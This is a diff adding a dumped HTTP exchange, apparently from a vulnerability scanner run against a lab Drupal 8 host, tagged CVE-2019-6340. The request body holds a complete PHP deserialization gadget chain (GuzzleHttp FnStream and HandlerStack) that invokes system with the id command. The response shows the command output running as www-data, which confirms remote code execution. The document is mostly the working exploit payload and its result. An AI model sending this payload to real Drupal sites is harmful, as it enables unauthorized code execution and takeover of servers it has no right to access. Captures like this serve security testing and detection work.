@@ -1,0 +1,34 @@
+[CVE-2019-6340] Dumped HTTP request for http://case-7fq.lab.test:18080/node?_format=hal_json
+
+
+POST /node?_format=hal_json HTTP/1.1
+Host: case-7fq.lab.test:18080
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:134.0) Gecko/20100101 Firefox/134.0
+Content-Length: 549
+Accept: application/hal+json
+Accept-Language: en
+<redacted>: <redacted>
+Content-Type: application/hal+json
+Accept-Encoding: gzip
+
+{"_links": {"type": {"href": "http://case-7fq.lab.test:18080/rest/type/node/article"}}, "title": [{"value": "rq-gd4-preflight-node"}], "field_link": [{"uri": "http://example.com/rq-gd4", "options": "O:24:\"GuzzleHttp\\Psr7\\FnStream\":1:{s:9:\"_fn_close\";a:2:{i:0;O:23:\"GuzzleHttp\\HandlerStack\":3:{s:32:\"\u0000GuzzleHttp\\HandlerStack\u0000handler\";s:2:\"id\";s:30:\"\u0000GuzzleHttp\\HandlerStack\u0000stack\";a:1:{i:0;a:2:{i:0;s:6:\"system\";i:1;s:1:\"x\";}}s:31:\"\u0000GuzzleHttp\\HandlerStack\u0000cached\";b:0;}i:1;s:7:\"resolve\";}}"}]}
+[CVE-2019-6340] Dumped HTTP response http://case-7fq.lab.test:18080/node?_format=hal_json
+
+HTTP/1.1 500 500 Service unavailable (with message)
+Transfer-Encoding: chunked
+Cache-Control: must-revalidate, no-cache, private
+Connection: keep-alive
+Content-Language: en
+Content-Type: text/plain; charset=UTF-8
+Date: Thu, 26 Nov 2026 10:08:13 GMT
+Expires: Sun, 19 Nov 1978 05:00:00 GMT
+Server: Apache/2.4.25 (Debian)
+Vary: 
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+X-Generator: Drupal 8 (https://www.drupal.org)
+X-Powered-By: PHP/7.2.15
+X-Ua-Compatible: IE=edge
+
+The website encountered an unexpected error. Please try again later.uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
